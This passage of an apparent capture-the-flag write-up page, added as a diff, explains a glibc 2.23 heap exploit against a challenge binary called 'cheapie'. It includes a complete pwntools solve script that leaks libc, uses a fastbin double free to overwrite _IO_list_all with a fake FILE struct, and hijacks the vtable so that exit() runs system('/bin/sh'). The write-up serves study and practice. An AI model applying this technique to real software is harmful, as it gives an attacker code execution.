+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">XXXX</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">XXXX</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="nf">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span><span class="o">*</span><span class="p">(</span><span class="mi">35</span><span class="o">-</span><span class="mi">16</span><span class="p">)</span> <span class="o">+</span> <span class="nf">p64</span><span class="p">(</span><span class="n">dummy_file_addr</span><span class="p">))</span>
+</code></pre></div></div>
+
+<p>now we exit the program by calling exit() (binary’s menu),
+libc’s exit() path calls _IO_flush_all_lockp(), which walks the linked list rooted at _IO_list_all, flushing every open stream. Since _IO_list_all now points at our fake file struct, the flush logic inspects our crafted _mode/_IO_write_ptr/_IO_write_base fields, decides the stream needs flushing, and calls fp-&gt;vtable-&gt;__overflow(fp, EOF). That’s our hijacked vtable entry: system(fp) and fp’s bytes are “/bin/sh\0” which leads us to getting a shell</p>
+
+<p>final solve script:</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">from</span> <span class="n">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+
+<span class="n">elf</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./cheapie_patched</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">libc</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./libc-2.23.so</span><span class="sh">'</span><span class="p">)</span>
+<span class="n">ld</span> <span class="o">=</span> <span class="nc">ELF</span><span class="p">(</span><span class="sh">'</span><span class="s">./ld-2.23.so</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">context</span><span class="p">.</span><span class="n">log_level</span> <span class="o">=</span> <span class="sh">'</span><span class="s">debug</span><span class="sh">'</span>
+<span class="k">if</span> <span class="ow">not</span> <span class="n">args</span><span class="p">.</span><span class="n">REMOTE</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">process</span><span class="p">([</span><span class="n">ld</span><span class="p">.</span><span class="n">path</span><span class="p">,</span> <span class="n">elf</span><span class="p">.</span><span class="n">path</span><span class="p">],</span> <span class="n">env</span><span class="o">=</span><span class="p">{</span><span class="sh">"</span><span class="s">LD_PRELOAD</span><span class="sh">"</span><span class="p">:</span> <span class="n">libc</span><span class="p">.</span><span class="n">path</span><span class="p">})</span>
+<span class="k">else</span><span class="p">:</span>
+    <span class="n">io</span> <span class="o">=</span> <span class="nf">remote</span><span class="p">(</span><span class="sh">"</span><span class="s">localhost</span><span class="sh">"</span><span class="p">,</span> <span class="mi">4000</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">malloc</span><span class="p">(</span><span class="n">size</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">1</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s">Amount in bytes [16-1024]: </span><span class="sh">"</span><span class="p">,</span> <span class="nf">str</span><span class="p">(</span><span class="n">size</span><span class="p">).</span><span class="nf">encode</span><span class="p">())</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">recvuntil</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">malloc(</span><span class="si">{</span><span class="n">size</span><span class="si">}</span><span class="s">) = </span><span class="sh">"</span><span class="p">.</span><span class="nf">encode</span><span class="p">())</span>
+    <span class="n">chunk_addr</span> <span class="o">=</span> <span class="nf">int</span><span class="p">(</span><span class="n">io</span><span class="p">.</span><span class="nf">recvline</span><span class="p">().</span><span class="nf">strip</span><span class="p">()[</span><span class="mi">2</span><span class="p">:],</span> <span class="mi">16</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">recvline</span><span class="p">()</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">send</span><span class="p">(</span><span class="n">data</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">chunk_addr</span>
+
+<span class="k">def</span> <span class="nf">free</span><span class="p">(</span><span class="n">addr</span><span class="p">):</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">2</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Address to free: </span><span class="sh">'</span><span class="p">,</span> <span class="nf">str</span><span class="p">(</span><span class="nf">hex</span><span class="p">(</span><span class="n">addr</span><span class="p">)).</span><span class="nf">encode</span><span class="p">())</span>
+
+<span class="k">def</span> <span class="nf">read</span><span class="p">(</span><span class="n">addr</span><span class="p">):</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">3</span><span class="sh">'</span><span class="p">)</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">Address to show (16-byte sneak peak): </span><span class="sh">'</span><span class="p">,</span> <span class="nf">hex</span><span class="p">(</span><span class="n">addr</span><span class="p">).</span><span class="nf">encode</span><span class="p">())</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">io</span><span class="p">.</span><span class="nf">recvline</span><span class="p">()</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">data</span><span class="p">.</span><span class="nf">strip</span><span class="p">()</span>
+    <span class="n">data</span> <span class="o">=</span> <span class="n">data</span><span class="p">.</span><span class="nf">replace</span><span class="p">(</span><span class="sa">b</span><span class="sh">"</span><span class="s"> </span><span class="sh">"</span><span class="p">,</span> <span class="sa">b</span><span class="sh">""</span><span class="p">)</span>
+    <span class="k">return</span> <span class="nb">bytearray</span><span class="p">.</span><span class="nf">fromhex</span><span class="p">(</span><span class="n">data</span><span class="p">.</span><span class="nf">decode</span><span class="p">(</span><span class="sh">"</span><span class="s">utf8</span><span class="sh">"</span><span class="p">))</span>
+
+<span class="k">def</span> <span class="nf">exit</span><span class="p">():</span>
+    <span class="n">io</span><span class="p">.</span><span class="nf">sendlineafter</span><span class="p">(</span><span class="sa">b</span><span class="sh">'</span><span class="s">&gt;&gt;&gt; </span><span class="sh">'</span><span class="p">,</span> <span class="sa">b</span><span class="sh">'</span><span class="s">4</span><span class="sh">'</span><span class="p">)</span>
+
+<span class="n">chunk0</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">AAAA</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">chunk1</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">BBBB</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">chunk0_addr: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">chunk0</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">chunk1_addr: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">chunk1</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk0</span><span class="p">)</span>
+
+<span class="n">chunk0_data</span> <span class="o">=</span> <span class="nf">read</span><span class="p">(</span><span class="n">chunk0</span><span class="p">)</span>
+<span class="n">main_arena_leak</span> <span class="o">=</span> <span class="nf">u64</span><span class="p">(</span><span class="n">chunk0_data</span><span class="p">[:</span><span class="mi">8</span><span class="p">])</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">main_arena leak: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">main_arena_leak</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">libc</span><span class="p">.</span><span class="n">address</span> <span class="o">=</span> <span class="n">main_arena_leak</span> <span class="o">-</span> <span class="mi">88</span> <span class="o">-</span> <span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">__malloc_hook</span> <span class="o">+</span> <span class="mh">0x10</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">libc base: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">address</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk1</span><span class="p">)</span>
+
+<span class="n">dummy_vtable</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">([</span>
+    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">3</span><span class="p">,</span>
+    <span class="nf">p64</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">system</span><span class="p">)</span>
+<span class="p">])</span>
+<span class="n">dummy_vtable_addr</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="n">dummy_vtable</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">dummy_vtable_addr: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">dummy_vtable_addr</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="n">dummy_file</span> <span class="o">=</span> <span class="nf">flat</span><span class="p">([</span>
+    <span class="sa">b</span><span class="sh">'</span><span class="s">/bin/sh</span><span class="se">\x00</span><span class="sh">'</span><span class="p">,</span>         <span class="c1"># 0x00 _flags
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mh">0x61</span><span class="p">),</span>              <span class="c1"># 0x08 _IO_read_ptr 
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">2</span><span class="p">,</span>             <span class="c1"># 0x10 - 0x18
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">1</span><span class="p">),</span>                 <span class="c1"># 0x20 _IO_write_base
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">2</span><span class="p">),</span>                 <span class="c1"># 0x28 _IO_write_ptr (must be &gt; write_base to trigger flush)
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">18</span><span class="p">,</span>            <span class="c1"># padding to reach 0xc0
+</span>    <span class="nf">p32</span><span class="p">(</span><span class="mi">0</span><span class="p">),</span>                 <span class="c1"># 0xc0 _mode (must be &lt;= 0)
+</span>    <span class="nf">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span> <span class="o">*</span> <span class="mi">20</span><span class="p">,</span>             <span class="c1"># padding to reach 0xd8
+</span>    <span class="nf">p64</span><span class="p">(</span><span class="n">dummy_vtable_addr</span><span class="p">),</span> <span class="c1"># 0xd8 vtable
+</span><span class="p">])</span>
+
+<span class="n">dummy_file_addr</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x100</span><span class="p">,</span> <span class="n">dummy_file</span><span class="p">)</span>
+<span class="n">log</span><span class="p">.</span><span class="nf">success</span><span class="p">(</span><span class="sa">f</span><span class="sh">"</span><span class="s">dummy_file_addr: </span><span class="si">{</span><span class="nf">hex</span><span class="p">(</span><span class="n">dummy_file_addr</span><span class="p">)</span><span class="si">}</span><span class="sh">"</span><span class="p">)</span>
+
+<span class="n">chunk2</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">CCCC</span><span class="sh">"</span><span class="p">)</span>
+<span class="n">chunk3</span> <span class="o">=</span> <span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">DDDD</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk2</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk3</span><span class="p">)</span>
+<span class="nf">free</span><span class="p">(</span><span class="n">chunk2</span><span class="p">)</span>
+
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="nf">p64</span><span class="p">(</span><span class="n">libc</span><span class="p">.</span><span class="n">sym</span><span class="p">.</span><span class="n">_IO_list_all</span> <span class="o">-</span> <span class="mi">35</span><span class="p">))</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">XXXX</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="sa">b</span><span class="sh">"</span><span class="s">XXXX</span><span class="sh">"</span><span class="p">)</span>
+<span class="nf">malloc</span><span class="p">(</span><span class="mh">0x68</span><span class="p">,</span> <span class="nf">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span><span class="o">*</span><span class="p">(</span><span class="mi">35</span><span class="o">-</span><span class="mi">16</span><span class="p">)</span> <span class="o">+</span> <span class="nf">p64</span><span class="p">(</span><span class="n">dummy_file_addr</span><span class="p">))</span>
+<span class="nf">exit</span><span class="p">()</span>
+
+<span class="n">io</span><span class="p">.</span><span class="nf">interactive</span><span class="p">()</span>
+</code></pre></div></div>
+
+
+                    </article>
+
+                    <footer class="page-footer">
+                        <div class="phrack-bar">-----------------------------------------------------------------------------</div>
+                        <div class="page-footer-row">
+                            <span>EOF</span>
+                            <a href="#top" class="page-footer-link" id="back-to-top">[ top ]</a>
+                        </div>
+                    </footer>
+                </div>
+            </main>
+        </div>
+    </div>
+    </div>
+
+    <script>
+        (function () {
+            var shell = document.getElementById('site-shell');
+            var btn = document.getElementById('sidebar-toggle');
+            if (shell && btn) {
+                btn.addEventListener('click', function () {
+                    var collapsed = shell.classList.toggle('sidebar-collapsed');
+                    btn.setAttribute('aria-expanded', String(!collapsed));
+                });
+            }
+
+            var select = document.getElementById('theme-select');
+            if (select) {
+                select.value = document.documentElement.getAttribute('data-theme') || 'night';
+                select.addEventListener('change', function () {
+                    document.documentElement.setAttribute('data-theme', select.value);
+                    localStorage.setItem('theme', select.value);
+                });
+            }
+
+            var topLink = document.getElementById('back-to-top');
+            if (topLink) {
+                topLink.addEventListener('click', function (e) {
+                    e.preventDefault();
+                    window.scrollTo(0, 0);
+                });
+            }
+
+        })();
+    </script>
+</body>
+</html>
